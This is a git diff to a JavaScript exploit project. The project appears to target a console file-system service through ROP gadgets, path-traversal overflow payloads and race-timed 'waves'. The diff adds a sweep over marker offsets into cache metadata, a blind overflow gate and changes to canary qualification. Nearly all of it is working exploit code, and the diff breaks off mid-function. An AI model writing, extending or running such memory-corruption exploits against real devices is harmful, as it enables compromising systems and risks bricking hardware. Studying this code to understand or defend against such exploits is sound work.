@@ -1,0 +1,904 @@
+diff --git a/README.md b/README.md
+index 8ac4b7401cb42e6a57080041a8644a86e90afb95..24bf45145c6372a7712a5bef8d0a5adc74eed314 100644
+--- a/README.md
++++ b/README.md
+@@ -138,6 +138,7 @@ The original code in this repository is distributed under the MIT license. See [
+ |---|---|
+ | [README.md](README.md) | Installation, usage, controls, and troubleshooting |
+ | [HOW_IT_WORKS.md](HOW_IT_WORKS.md) | Exploit internals and timing behavior |
++| [DETERMINISTIC_IMPLEMENTATION.md](DETERMINISTIC_IMPLEMENTATION.md) | Staged plan for measuring runtime values and sweeping the canary marker |
+ | [BRICK_RISKS.md](BRICK_RISKS.md) | Failure states and recovery guidance |
+ | [THIRD_PARTY_NOTICES.md](THIRD_PARTY_NOTICES.md) | Third-party code notices and licenses |
+ | [AGENTS.md](AGENTS.md) | Repository instructions for contributors and agents |
+diff --git a/package.json b/package.json
+index f89fd6e842638e89826cc2567e7623cf6604564d..d6d023ea07bbb6394a380f47aac2e8b72387d8e1 100644
+--- a/package.json
++++ b/package.json
+@@ -8,7 +8,7 @@
+     "build": "node tools/build.mjs",
+     "persist": "node tools/persist.mjs",
+     "send": "node tools/send.mjs",
+-    "check": "npm run lint && npm run format:check && node tools/check.mjs",
++    "check": "npm run lint && npm run format:check && node tools/test-wave-payload.mjs && node tools/test-marker-candidate.mjs && node tools/check.mjs",
+     "example:user-storage": "node tools/send.mjs --entry examples/user-storage.mjs",
+     "lint": "node tools/lint-globals.mjs --check && oxlint --deny-warnings && node tools/lint-predicates.mjs",
+     "lint:fix": "oxlint --fix && npm run format",
+diff --git a/src/core.js b/src/core.js
+index 45c3cf2bc503f5fb26b22fd0386bec0018a6ae5a..1b8a8af5973edcc625e6ca304cd2cfeb13ee2383 100644
+--- a/src/core.js
++++ b/src/core.js
+@@ -71,7 +71,7 @@ const {
+     readAllocationCounters,
+ } = coreRuntime;
+ 
+-const BASE_ATTEMPTS = 10;
++const BASE_ATTEMPTS = 5;
+ const MAX_TOTAL_ATTEMPTS = BASE_ATTEMPTS + 1; // One extra slot for the allocation-order fallback test.
+ const RETRY_PAUSE_MS = 100;
+ 
+@@ -180,7 +180,8 @@ export async function run() {
+ 
+ /** Run attempts until one succeeds, the state turns unsafe, the user stops the run, or the retry limit is reached. */
+ async function runAttemptLoop({defaultTimingConfig, runControl, runTotals}) {
+-    let attemptLimit = BASE_ATTEMPTS;
++    const benchMode = defaultTimingConfig.CANARY_BENCH_MODE === true;
++    let attemptLimit = benchMode ? 5 : BASE_ATTEMPTS;
+     let timingSchedule = cloneTimingSchedule(defaultTimingConfig);
+     let usePreReservation = false;
+     let preReservationFallbackUsed = false;
+@@ -225,8 +226,8 @@ async function runAttemptLoop({defaultTimingConfig, runControl, runTotals}) {
+             return;
+         }
+ 
+-        const fallbackAvailable = canTestPreReservationFallback(attempt, result,
+-                                                                preReservationFallbackUsed);
++        const fallbackAvailable = !benchMode &&
++            canTestPreReservationFallback(attempt, result, preReservationFallbackUsed);
+         const anotherAttemptWillRun = attempt < attemptLimit || fallbackAvailable;
+ 
+         if (result.nextTimingSchedule && anotherAttemptWillRun) {
+@@ -245,7 +246,11 @@ async function runAttemptLoop({defaultTimingConfig, runControl, runTotals}) {
+ 
+             await log("Cleanup was verified. The next attempt will open the reservation group before candidate storage.");
+         } else if (result.retryWithPreReservation && !preReservationFallbackUsed) {
+-            await log("The hard attempt limit was reached; the alternate candidate allocation order was not tested.");
++            if (benchMode) {
++                await log("Canary bench mode allows one attempt; the alternate candidate allocation order was not tested.");
++            } else {
++                await log("The hard attempt limit was reached; the alternate candidate allocation order was not tested.");
++            }
+         } else if (usePreReservation && result.preReservationTested) {
+             usePreReservation = false;
+             await log("The reservation-first candidate attempt finished; later attempts will use the default order.");
+@@ -387,6 +392,11 @@ async function runTrackedAttempt(usePreReservation = false,
+ async function runPayload(attemptState, runControl = null,
+                           timingSchedule = null) {
+     const config = applyTimingSchedule(createFspIdentityConfig(), timingSchedule);
++
++    if (attemptState.markerOffset === null) {
++        attemptState.markerOffset = config.MARKER_OFFSET;
++    }
++
+     const helpers = createFspIdentityHelpers({
+         optimizeRootCandidateScan: true,
+         collectRootScanTiming: true
+@@ -660,7 +670,9 @@ async function runCanaryPhase(ctx) {
+     ctx.workerStateSafe = false;
+ 
+     const canary = await runCanaryStage({
+-        config, helpers,
++        config,
++        markerOffset: attemptState.markerOffset,
++        helpers,
+         resources: {
+             buffers: ctx.buffers, handles, packets: ctx.packets,
+             pktBuf: ctx.pktBuf, rawScheduling: ctx.rawScheduling,
+@@ -1286,6 +1298,10 @@ function applyCanaryAttemptState(attemptState, canary) {
+     attemptState.positiveWindows = patch.positiveWindows;
+     attemptState.qualifiedCanaryFlips = patch.qualifiedCanaryFlips;
+ 
++    if (Number.isSafeInteger(patch.markerOffset)) {
++        attemptState.markerOffset = patch.markerOffset;
++    }
++
+     if (patch.timingAdjustment) {
+         attemptState.timingAdjustment = patch.timingAdjustment;
+         attemptState.nextTimingSchedule = patch.nextTimingSchedule;
+@@ -1330,11 +1346,13 @@ function buildAnalysisResources(ctx) {
+ 
+ /** Everything the copy waves need, plus the fields the address phases read later. */
+ function buildAddressCopy(ctx) {
+-    const {config, canary, handles, packets, scratch, waves} = ctx;
++    const {attemptState, config, canary, handles, packets, scratch, waves} = ctx;
+     const {candidate} = ctx;
+ 
+     return stampAliasResults({
+-        config, REQ: packets.REQ,
++        config,
++        markerOffset: attemptState.markerOffset,
++        REQ: packets.REQ,
+         dirtyFilePath: scratch.dirtyFilePath,
+         dirtyWriteBuf: canary.control.dirtyWriteBuf,
+         dirtyWritePkt: canary.control.dirtyWritePkt,
+@@ -1563,6 +1581,7 @@ function createPermissionMessage(permissionProven) {
+ function createAttemptState(usePreReservation) {
+     return {
+         usePreReservation: usePreReservation === true,
++        markerOffset: null,
+         preReservationTested: false,
+         retryWithPreReservation: false,
+         permissionProven: false,
+diff --git a/src/core/config.mjs b/src/core/config.mjs
+index 275935922cc1161f473f28481ae5a55e35a1ed00..51811e03e85a0c4a26b2791dffa52ce92f83fbc4 100644
+--- a/src/core/config.mjs
++++ b/src/core/config.mjs
+@@ -12,7 +12,12 @@ export function createFspIdentityConfig() {
+     var SLOT_SIZE = 0x800;
+     var WAVE_READ_SIZE = 0x10000;    // 64 KiB IStorage::Read per wave
+     var DIRTY_FILE_SIZE = 0x700000;  // 7 MiB dirty write (1 MiB headroom under BC save cap)
+-    var MAX_CONTROL_WAVES = 13;      // user-capped per launch
++    var MAX_TOTAL_CANARY_WAVES = 25; // Thirteen control waves plus twelve marker probes
++    var MAX_CONTROL_WAVES = 13;
++    var MAX_MARKER_PROBES = 12;      // One blind gate, the hint, and ten grid candidates centered on 0x2340
++    var MARKER_SWEEP_MIN_OFFSET = 0x1500;
++    var MARKER_SWEEP_MAX_OFFSET = 0x2700; // Highest grid point that fits the five-piece payload
++    var MARKER_SWEEP_STEP = 0x200;
+     // While this flag is on, a run stops at canary qualification instead of chasing the full exploit.
+     var CANARY_BENCH_MODE = false;
+     var MAX_CACHE_WAVES_PER_STEP = 10; // limit per field-copy or retirement step
+@@ -28,7 +33,7 @@ export function createFspIdentityConfig() {
+     var PINNING_ALLOCATION_BYTES = 6960;
+     var HEAP_JITTER_BYTES = 192;
+     var ALIAS_OFFSET = 0x1400000;    // 20 MiB alias target
+-    var MARKER_OFFSET = 0x2340;      // byte offset into cache entry metadata
++    var MARKER_OFFSET = 0x2100;      // byte offset into cache entry metadata
+     var WINDOW_MINIMUM_CACHE_HELD = 0x2600; // reference receive-window floor
+     // One more reference guard, applied the same way to every field copy.
+     var FIELD_MINIMUM_CACHE_HELD = 0x2810;
+@@ -98,7 +103,12 @@ export function createFspIdentityConfig() {
+         SLOT_SIZE,
+         WAVE_READ_SIZE,
+         DIRTY_FILE_SIZE,
++        MAX_TOTAL_CANARY_WAVES,
+         MAX_CONTROL_WAVES,
++        MAX_MARKER_PROBES,
++        MARKER_SWEEP_MIN_OFFSET,
++        MARKER_SWEEP_MAX_OFFSET,
++        MARKER_SWEEP_STEP,
+         CANARY_BENCH_MODE,
+         MAX_CACHE_WAVES_PER_STEP,
+         MAX_ADDRESS_CANDIDATES,
+diff --git a/src/core/helpers/cache.mjs b/src/core/helpers/cache.mjs
+index f040a6217ccd00a15d7cd21588c05b21bf7fd008..3bc50098f32397ebfa628d7d42d9ed533ff16f08 100644
+--- a/src/core/helpers/cache.mjs
++++ b/src/core/helpers/cache.mjs
+@@ -34,6 +34,7 @@ const {
+ export async function installAddressHeader(input) {
+     const config = input.config;
+     const desiredBytes = input.desiredBytes;
++    const markerOffset = input.markerOffset;
+     let stageName = input.stageName;
+     const REQ = input.REQ;
+     let candidateCacheNeedsRetirement = input.candidateCacheNeedsRetirement;
+@@ -115,7 +116,8 @@ export async function installAddressHeader(input) {
+             resetWaveState(waveData.frames, waveData.backups, REQ,
+                            waveData.pktBackups, gates, waveExtra);
+             var payloadSetup = configurePayload(step.bytes,
+-                                                {config, REQ, fragmentBufs, triggerBuf});
++                                                {config, markerOffset, REQ,
++                                                    fragmentBufs, triggerBuf});
+ 
+             if (!payloadSetup.configured) {
+                 return copyResult(false);
+diff --git a/src/core/helpers/wave.mjs b/src/core/helpers/wave.mjs
+index 5ff0b85d715f508b5a5d0f4423c979a841e863ec..5132a9c9b14d361e4525cc104e80bc6993eaf0c8 100644
+--- a/src/core/helpers/wave.mjs
++++ b/src/core/helpers/wave.mjs
+@@ -1,4 +1,5 @@
+ import coreRuntime from "../runtime.mjs";
++import {qualifiesBlindPositive} from "../wave/marker-candidate.mjs";
+ 
+ const {
+     FRAME_SENTINEL,
+@@ -33,6 +34,21 @@ const {
+ 
+ // ----- Wave planning and configuration -----
+ 
++/** Check that a marker, its content, and its terminator fit the supported payload range. */
++function isValidMarkerRange(markerOffset, contentLength, trailingBytes, payloadLimit) {
++    if (!Number.isSafeInteger(markerOffset) || !Number.isSafeInteger(contentLength) ||
++        !Number.isSafeInteger(trailingBytes) || !Number.isSafeInteger(payloadLimit)) {
++        return false;
++    }
++
++    if (markerOffset < 4 || contentLength < 0 || trailingBytes < 0 || payloadLimit < 0) {
++        return false;
++    }
++
++    const payloadEnd = markerOffset + contentLength + trailingBytes;
++    return Number.isSafeInteger(payloadEnd) && payloadEnd <= payloadLimit;
++}
++
+ /** Build one worker plan per role: the packet, the handle and the frame steps it sends. */
+ export function buildPlans(input) {
+     const config = input.config;
+@@ -142,26 +158,45 @@ export function configureProfile(profile, input) {
+     const REQ = input.REQ;
+     const SCRATCH_DIR = input.SCRATCH_DIR;
+     const extentTotal = input.extentTotal;
++    const markerOffset = input.markerOffset;
+     const fragmentBufs = input.fragmentBufs;
+     const segments = input.segments;
+     const selectedDir = input.selectedDir;
+     const triggerBuf = input.triggerBuf;
+-    var payload = new Array(extentTotal);
+-    var positive = profile === "positive";
+-    for (var i = 0; i < extentTotal; i++) {
+-        payload[i] = positive ? 0x42 : 0x2F;
++
++    const maximumPayloadBytes = config.SLOT_SIZE * (fragmentBufs.length + 1);
++    const positive = profile === "positive";
++    const blindPositive = profile === "blind-positive";
++    let payloadLength = extentTotal;
++
++    if (positive) {
++        if (!isValidMarkerRange(markerOffset, selectedDir.length, 1, maximumPayloadBytes) ||
++            !Number.isSafeInteger(extentTotal) || extentTotal < 1 ||
++            extentTotal > maximumPayloadBytes) {
++            return {configured: false, error: "marker-out-of-range"};
++        }
++
++        payloadLength = Math.max(extentTotal, markerOffset + selectedDir.length + 1);
++    }
++
++    var payload = new Array(payloadLength);
++    var overflowProfile = positive || blindPositive;
++    for (var i = 0; i < payloadLength; i++) {
++        payload[i] = overflowProfile ? 0x42 : 0x2F;
+     }
+-    payload[extentTotal - 1] = 0;
++    payload[payloadLength - 1] = 0;
+ 
+     if (positive) {
+-        for (var fs = config.POSITIVE_FILL_SEGMENT; fs < 0x2340; fs += config.POSITIVE_FILL_SEGMENT + 1) {
++        for (var fs = config.POSITIVE_FILL_SEGMENT; fs < markerOffset; fs += config.POSITIVE_FILL_SEGMENT + 1) {
+             payload[fs] = 0x2F;
+         }
+-        writeIntoPayload(payload, selectedDir, 0x2340);
+-        for (var i = 0x2340 + selectedDir.length; i < config.EXTENT_SIZE; i++) {
++        writeIntoPayload(payload, selectedDir, markerOffset);
++        for (var i = markerOffset + selectedDir.length; i < payloadLength - 1; i++) {
+             payload[i] = 0x2F;
+         }
+         writeIntoPayload(payload, "/..\\", 0);
++    } else if (blindPositive) {
++        writeIntoPayload(payload, "/..\\", 0);
+     } else if (profile === "extent-absent" || profile === "extent-present") {
+         writeIntoPayload(payload, SCRATCH_DIR + "/", 0);
+         for (var i = 0; i < segments.length; i++) {
+@@ -198,14 +233,21 @@ export function configurePayload(tailBytes, input) {
+     const REQ = input.REQ;
+     const fragmentBufs = input.fragmentBufs;
+     const triggerBuf = input.triggerBuf;
+-    var payloadLen = config.MARKER_OFFSET + tailBytes.length + 1;
++    const markerOffset = input.markerOffset;
++    const maximumPayloadBytes = config.SLOT_SIZE * (fragmentBufs.length + 1);
++
++    if (!isValidMarkerRange(markerOffset, tailBytes.length, 1, maximumPayloadBytes)) {
++        return {configured: false, error: "marker-out-of-range"};
++    }
++
++    var payloadLen = markerOffset + tailBytes.length + 1;
+     var payload = new Array(payloadLen);
+     for (var i = 0; i < payloadLen; i++) {
+         payload[i] = 0x42;
+     }
+     payload[0] = 0x2F; payload[1] = 0x2E; payload[2] = 0x2E; payload[3] = 0x5C;
+     for (var i = 0; i < tailBytes.length; i++) {
+-        payload[config.MARKER_OFFSET + i] = tailBytes[i];
++        payload[markerOffset + i] = tailBytes[i];
+     }
+     payload[payloadLen - 1] = 0;
+ 
+@@ -731,7 +773,8 @@ export function analyzeWave(profile, wave, waveData, group, createPinThisWave, i
+     var reservationExpected = group.reserved === 59 &&
+         group.failures.length === 0 && group.outer !== 0;
+     var releaseWasSent = sendCodes[9] === 0;
+-    var isPositiveProfile = profile === "positive" || profile.indexOf("cache") === 0;
++    var isPositiveProfile = profile === "positive" || profile === "blind-positive" ||
++        profile.indexOf("cache") === 0;
+     var pathsExpected = fillerResults.every(function(r) {
+         var canonical = canonicalResultCode(r);
+         return canonical === 0x202 ||
+@@ -742,6 +785,15 @@ export function analyzeWave(profile, wave, waveData, group, createPinThisWave, i
+ 
+     var postCanaryHealthy = health.transport === 0 &&
+         health.result === 0 && health.type === 1;
++    var blindPositiveGate = profile === "blind-positive" && qualifiesBlindPositive({
++        allTransportsValid: transportOk === config.WORKER_COUNT,
++        canaryTransportValid: sendCodes[6] === 0,
++        canaryResult: canaryResult,
++        canaryType: canaryType,
++        preCanaryHealth: input.preCanaryHealth,
++        postCanaryHealth: {healthy: postCanaryHealthy},
++        changedPaths: changedPaths
++    });
+     var triggerCanonical = triggerResult & 0x3FFFFF;
+ 
+     var wc = checkWindow({
+@@ -818,6 +870,8 @@ export function analyzeWave(profile, wave, waveData, group, createPinThisWave, i
+         roleTimings: roleTimings,
+         canaryType: canaryType,
+         canaryResult: canaryResult,
++        preCanaryHealth: input.preCanaryHealth,
++        blindPositiveGate: blindPositiveGate,
+         triggerType: triggerType,
+         selectedMarker: selectedMarker,
+         observedCanaryRedirect: observedCanaryRedirect,
+diff --git a/src/core/log-format.mjs b/src/core/log-format.mjs
+index ab95edce1813cecaa791040db69082e0b077bd15..14e79306ad7fe675e75345bdf67edcc3de443413 100644
+--- a/src/core/log-format.mjs
++++ b/src/core/log-format.mjs
+@@ -547,6 +547,9 @@ const CANARY_STATE_LABELS = {
+     "raw-flip-outside-window": "flip outside qualified window",
+     "post-health-failure": "post-flip health check failed",
+     "worker-unsafe": "worker state unsafe",
++    "control-budget-exhausted": "control-wave budget exhausted",
++    "blind-gate-failed": "blind overflow gate failed",
++    "marker-search-inconclusive": "marker search inconclusive",
+     "user-stopped": "stopped by user"
+ };
+ 
+@@ -595,6 +598,9 @@ export function formatCanaryResult(control, config) {
+                 ? ", outside-window flips=" + control.positiveOutsideWindowFlips
+                 : "")
+         : "positive waves=not run";
++    const markerProbeSummary = control.markerProbeOffsets?.length
++        ? "marker candidates=0x" + control.markerProbeOffsets.map(offset => offset.toString(16)).join(",0x")
++        : "marker candidates=not run";
+     const controlSummary = control.controlsQualified
+         ? "controls=passed"
+         : failedControls.length
+@@ -602,7 +608,8 @@ export function formatCanaryResult(control, config) {
+             : "controls incomplete";
+ 
+     if (control.canaryQualified) {
+-        return "CANARY FLIPPED · " + positiveSummary;
++        return "CANARY FLIPPED at marker 0x" + control.markerOffset.toString(16) +
++            " · " + positiveSummary;
+     }
+ 
+     const outcome = control.campaignState === "worker-unsafe"
+@@ -613,6 +620,7 @@ export function formatCanaryResult(control, config) {
+                 ? "Canary flip rejected"
+                 : "Canary not qualified";
+     return outcome + " (" + label + ") · " + controlSummary + " · " + positiveSummary +
++        " · " + markerProbeSummary +
+         " · workers=" + (control.workerStateSafe ? "safe" : "unsafe") + " · stop=" + humanStopReason(control) +
+         issueSummary;
+ }
+diff --git a/src/core/steps/alias.mjs b/src/core/steps/alias.mjs
+index decd6aa7811c0dc8219f04c90ad046f7c9dbf59f..31b3e0d0e8f131dcff830177dd74a10baf9d24bb 100644
+--- a/src/core/steps/alias.mjs
++++ b/src/core/steps/alias.mjs
+@@ -192,6 +192,7 @@ export async function installCacheAlias({
+     const {
+         REQ,
+         analysis,
++        markerOffset,
+         dirtyFilePath,
+         dirtyWriteBuf,
+         dirtyWritePkt,
+@@ -293,8 +294,13 @@ export async function installCacheAlias({
+ 
+                     resetWaveState(waveData.frames, waveData.backups, REQ,
+                                    waveData.pktBackups, gates, waveExtra);
+-                    const payloadSetup = helpers.configurePayload(step.bytes, {config, REQ,
+-                        fragmentBufs: fragmentBufs, triggerBuf: triggerBuf});
++                    const payloadSetup = helpers.configurePayload(step.bytes, {
++                        config,
++                        markerOffset,
++                        REQ,
++                        fragmentBufs,
++                        triggerBuf
++                    });
+ 
+                     if (!payloadSetup.configured) {
+                         stepHardFailure = "payload-setup-failed";
+diff --git a/src/core/steps/canary.mjs b/src/core/steps/canary.mjs
+index 716dfd8c4b560350ea0e363e7b0ac9e73407400d..0b33d4936161c93aa83dd5c8bc90a1eabf164539 100644
+--- a/src/core/steps/canary.mjs
++++ b/src/core/steps/canary.mjs
+@@ -5,6 +5,11 @@ import {
+ } from "../logger.mjs";
+ import {formatWaveSummaryLine} from "../wave/summary.mjs";
+ import {formatWaveVectorLine, proposePositiveTimingAdjustment} from "../wave/canary-feedback.mjs";
++import {
++    classifyCanaryBudget,
++    classifyMarkerCandidate,
++    createMarkerCandidates
++} from "../wave/marker-candidate.mjs";
+ 
+ const {
+     GADGET_MEMSET,
+@@ -36,13 +41,14 @@ export const WINDOW_RATE_THRESHOLD = 0.8;
+  */
+ export async function runCanaryStage({
+     config,
++    markerOffset,
+     helpers,
+     resources,
+     shouldStop,
+     attemptNumber
+ }) {
+     const control = await runCanaryCampaign({
+-        config, helpers, resources, shouldStop, attemptNumber
++        config, markerOffset, helpers, resources, shouldStop, attemptNumber
+     });
+ 
+     let message;
+@@ -50,7 +56,13 @@ export async function runCanaryStage({
+     if (control?.stoppedByUser) {
+         message = "Stopped by user after the current wave; no further waves will launch.";
+     } else if (control?.canaryQualified) {
+-        message = "CANARY FLIPPED";
++        message = "CANARY FLIPPED at marker offset 0x" + control.markerOffset.toString(16);
++    } else if (control?.campaignState === "control-budget-exhausted") {
++        message = "Control-wave budget exhausted; marker probing did not start.";
++    } else if (control?.campaignState === "blind-gate-failed") {
++        message = "Blind overflow gate failed; marker probing did not start.";
++    } else if (control?.campaignState === "marker-search-inconclusive") {
++        message = "Marker search stopped inconclusively.";
+     } else if (control?.positiveWindows) {
+         message = "Canary did not flip.";
+     } else {
+@@ -78,6 +90,10 @@ export async function runCanaryStage({
+         qualifiedCanaryFlips: control?.positiveQualifiedFlips || 0
+     };
+ 
++    if (control?.canaryQualified && Number.isSafeInteger(control.markerOffset)) {
++        attemptStatePatch.markerOffset = control.markerOffset;
++    }
++
+     if (control?.timingAdjustment) {
+         attemptStatePatch.timingAdjustment = control.timingAdjustment;
+         attemptStatePatch.nextTimingSchedule = control.timingSchedule;
+@@ -96,15 +112,28 @@ export async function runCanaryStage({
+ 
+ // ----- Campaign orchestration -----
+ 
+-/** Launch the control waves, then the positive waves, until one flips or the wave budget runs out. */
++/** Run controls, the blind gate, then the hint-first candidate grid within reserved wave budgets. */
+ async function runCanaryCampaign({
+     config,
++    markerOffset,
+     helpers,
+     resources,
+     shouldStop = null,
+     attemptNumber = null
+ }) {
+-    const campaign = createCanaryCampaignState(resources.handles.pinHandle);
++    const markerCandidateSetup = createMarkerCandidates(markerOffset,
++                                                        config.MARKER_SWEEP_MIN_OFFSET,
++                                                        config.MARKER_SWEEP_MAX_OFFSET,
++                                                        config.MARKER_SWEEP_STEP
++    );
++    const campaign = createCanaryCampaignState(resources.handles.pinHandle,
++                                               markerCandidateSetup.ok ? markerCandidateSetup.offsets : []
++    );
++
++    if (!markerCandidateSetup.ok) {
++        campaign.workflowStopReason = "marker-sweep-config-invalid";
++    }
++
+     const dirtyWriteBuf = allocPage(config.DIRTY_FILE_SIZE + 0x2000);
+     call_rop(GADGET_MEMSET, dirtyWriteBuf, 0x66n, BigInt(config.DIRTY_FILE_SIZE));
+     const dirtyWritePkt = allocPage(0x2000);
+@@ -115,21 +144,52 @@ async function runCanaryCampaign({
+      */
+     await waitMs(0);
+ 
+-    for (let waveIndex = 0; waveIndex < config.MAX_CONTROL_WAVES; waveIndex++) {
++    while (campaign.wavesAttempted < config.MAX_TOTAL_CANARY_WAVES) {
+         if (shouldStop?.()) {
+             campaign.stoppedByUser = true;
+             campaign.workflowStopReason = "stopped-by-user";
+             break;
+         }
+ 
+-        if (campaign.canaryQualified) {
++        if (campaign.canaryQualified || campaign.workflowStopReason) {
+             break;
+         }
+ 
+-        const waveNumber = waveIndex + 1;
+         const profile = campaign.nextProfile;
++        const budget = classifyCanaryBudget({
++            profile,
++            totalWaves: campaign.wavesAttempted,
++            controlWaves: campaign.controlWaves,
++            markerProbes: campaign.markerProbes,
++            config
++        });
++
++        if (!budget.allowed) {
++            campaign.workflowStopReason = budget.reason;
++            break;
++        }
++
++        const markerProbe = budget.category === "marker";
++        const waveNumber = campaign.wavesAttempted + 1;
++        const waveMarkerOffset = profile === "positive"
++            ? campaign.currentMarkerOffset
++            : markerOffset;
++
++        campaign.wavesAttempted++;
++
++        if (markerProbe) {
++            campaign.markerProbes++;
++
++            if (profile === "positive") {
++                campaign.markerProbeOffsets.push(waveMarkerOffset);
++            }
++        } else {
++            campaign.controlWaves++;
++        }
++
+         const waveRun = runCanaryWave({
+             config,
++            markerOffset: waveMarkerOffset,
+             helpers,
+             resources,
+             campaign,
+@@ -147,6 +207,8 @@ async function runCanaryCampaign({
+ 
+         const waveLogLines = createCanaryWaveLogLines({
+             config,
++            campaign,
++            markerOffset: waveMarkerOffset,
+             profile,
+             result: waveRun.result,
+             waveNumber
+@@ -180,6 +242,11 @@ async function runCanaryCampaign({
+         }
+     }
+ 
++    if (!campaign.canaryQualified && !campaign.workflowStopReason &&
++        campaign.wavesAttempted >= config.MAX_TOTAL_CANARY_WAVES) {
++        campaign.workflowStopReason = "total-wave-budget-exhausted";
++    }
++
+     return createCanaryCampaignResult({
+         campaign,
+         config,
+@@ -193,6 +260,7 @@ async function runCanaryCampaign({
+ /** Run one wave and leave the campaign's next-profile decision untouched. */
+ function runCanaryWave({
+     config,
++    markerOffset,
+     helpers,
+     resources,
+     campaign,
+@@ -203,6 +271,7 @@ function runCanaryWave({
+ }) {
+     const preparedWave = prepareCanaryWave({
+         config,
++        markerOffset,
+         helpers,
+         resources,
+         campaign,
+@@ -273,6 +342,7 @@ function runCanaryWave({
+ /** Prepare the requests and the reservation group. The caller owns that group once the wave succeeds. */
+ function prepareCanaryWave({
+     config,
++    markerOffset,
+     helpers,
+     resources,
+     campaign,
+@@ -291,10 +361,30 @@ function prepareCanaryWave({
+         waveInfrastructure
+     } = resources;
+     const {REQ} = packets;
+-    const {dirtyFilePath, SCRATCH_DIR, segments, selectedDir} = scratch;
++    const {dirtyFilePath, canaryPath, setupPath, setupPkt, SCRATCH_DIR, segments, selectedDir} = scratch;
+     const {extentTotal, fragmentBufs, triggerBuf} = buffers;
+     const {rootSession, savedHandle} = handles;
+     const {gates, sendIndices, waveData, waveExtra} = waveInfrastructure;
++    let preCanaryHealth = null;
++
++    if (profile === "blind-positive") {
++        const preCanaryReply = helpers.queryCanaryHealth({
++            canaryPath,
++            savedHandle,
++            setupPath,
++            setupPkt
++        });
++
++        if (preCanaryReply.transport !== 0 || preCanaryReply.result !== 0 ||
++            preCanaryReply.type !== 1) {
++            return {
++                ok: false,
++                workflowStopReason: "blind-pre-wave-canary-unhealthy"
++            };
++        }
++
++        preCanaryHealth = {...preCanaryReply, healthy: true};
++    }
+ 
+     if (!writeDirtyData(savedHandle, dirtyFilePath, config.DIRTY_FILE_SIZE,
+                         dirtyWriteBuf, dirtyWritePkt)) {
+@@ -321,6 +411,7 @@ function prepareCanaryWave({
+ 
+     const profileSetup = helpers.configureProfile(profile, {
+         config,
++        markerOffset,
+         REQ,
+         SCRATCH_DIR,
+         extentTotal,
+@@ -382,7 +473,8 @@ function prepareCanaryWave({
+         betweenStats,
+         renameInputBefore,
+         group,
+-        createPinThisWave
++        createPinThisWave,
++        preCanaryHealth
+     };
+ }
+ 
+@@ -445,7 +537,8 @@ function analyzeCanaryWave({
+         resources,
+         pinFirstWaveQualified: campaign.pinFirstWaveQualified,
+         pinHandle: campaign.pinHandle,
+-        renameInputBefore: preparedWave.renameInputBefore
++        renameInputBefore: preparedWave.renameInputBefore,
++        preCanaryHealth: preparedWave.preCanaryHealth
+     });
+     const result = helpers.analyzeWave(profile, workerRun.wave,
+                                        resources.waveInfrastructure.waveData,
+@@ -487,9 +580,11 @@ function recordPositiveCanaryWave(campaign, {waveNumber, profile, w9DelayNs, bet
+ 
+ // ----- Campaign state and analysis -----
+ 
+-function createCanaryCampaignState(pinHandle) {
++function createCanaryCampaignState(pinHandle, markerOffsets) {
+     return {
+         canaryQualified: false,
++        blindPositivePassed: false,
++        controlWaves: 0,
+         controls: {
+             abortControlPassed: false,
+             abortHoleControlPassed: false,
+@@ -497,6 +592,13 @@ function createCanaryCampaignState(pinHandle) {
+             negativeControlPassed: false
+         },
+         nextProfile: "abort-control",
++        markerCandidates: markerOffsets,
++        markerCandidateIndex: 0,
++        currentMarkerOffset: markerOffsets[0] ?? null,
++        markerOffset: null,
++        markerProbeOffsets: [],
++        markerProbes: 0,
++        lastMarkerDecision: null,
+         pinFirstWaveQualified: false,
+         pinHandle,
+         pinQualificationDiagnostics: null,
+@@ -513,6 +615,7 @@ function createCanaryCampaignState(pinHandle) {
+         profileCounts: Object.create(null),
+         stoppedByUser: false,
+         verboseAttemptHeaderWritten: false,
++        wavesAttempted: 0,
+         wavesJoined: 0,
+         wavesStarted: 0,
+         workerStateSafe: true,
+@@ -525,7 +628,8 @@ function createCanaryWaveAnalysisInput({
+     resources,
+     pinFirstWaveQualified,
+     pinHandle,
+-    renameInputBefore
++    renameInputBefore,
++    preCanaryHealth
+ }) {
+     const {
+         handles,
+@@ -557,7 +661,8 @@ function createCanaryWaveAnalysisInput({
+         setupPath: scratch.setupPath,
+         setupPkt: scratch.setupPkt,
+         renamePathBuffers,
+-        renameInputBefore
++        renameInputBefore,
++        preCanaryHealth
+     };
+ }
+ 
+@@ -640,9 +745,9 @@ function createPositiveWaveSummary({waveNumber, profile, w9DelayNs, betweenStats
+ // ----- Campaign transitions and reporting -----
+ 
+ /**
+- * Walk the qualification sequence, one profile per wave: abort, abort-hole,
+- * extent-absent, extent-present, negative control, then positive waves until one
+- * flips. A profile that fails is replayed, never skipped.
++ * Walk the qualification sequence, one profile per wave: controls, blind gate,
++ * then exact marker candidates. Failed controls are replayed; an invalid marker
++ * probe stops the sweep instead of advancing to another offset.
+  */
+ function advanceCanaryProfile(campaign, profile, result) {
+     const controls = campaign.controls;
+@@ -682,22 +787,59 @@ function advanceCanaryProfile(campaign, profile, result) {
+         controls.negativeControlPassed = result.negativeControl;
+ 
+         if (controls.negativeControlPassed) {
+-            campaign.nextProfile = "positive";
++            campaign.nextProfile = "blind-positive";
+         } else {
+             campaign.nextProfile = "negative";
+         }
++    } else if (profile === "blind-positive") {
++        campaign.blindPositivePassed = result.blindPositiveGate === true;
++
++        if (campaign.blindPositivePassed) {
++            campaign.nextProfile = "positive";
++        } else {
++            campaign.workflowStopReason = "blind-positive-gate-failed";
++        }
+     } else if (profile === "positive") {
+-        campaign.canaryQualified = result.canaryRedirect;
+-        campaign.nextProfile = "positive";
++        const decision = classifyMarkerCandidate(result, campaign.workerStateSafe);
++        campaign.lastMarkerDecision = decision;
++
++        if (decision.action === "accept") {
++            campaign.canaryQualified = true;
++            campaign.markerOffset = campaign.currentMarkerOffset;
++            return;
++        }
++
++        if (decision.action === "stop") {
++            campaign.workflowStopReason = "marker-probe-inconclusive-" + decision.reason;
++            return;
++        }
++
++        campaign.markerCandidateIndex++;
++
++        if (campaign.markerCandidateIndex >= campaign.markerCandidates.length) {
++            campaign.workflowStopReason = "marker-candidate-grid-exhausted";
++            return;
++        }
++
++        campaign.currentMarkerOffset = campaign.markerCandidates[campaign.markerCandidateIndex];
+     }
+ }
+ 
+-function createCanaryWaveLogLines({config, profile, result, waveNumber}) {
++function createCanaryWaveLogLines({config, campaign, markerOffset, profile, result, waveNumber}) {
+     if (!isVerboseLogging()) {
+         return null;
+     }
+ 
+     const lines = [formatWaveSummaryLine(waveNumber, profile, result, null, config)];
++
++    if (profile === "positive") {
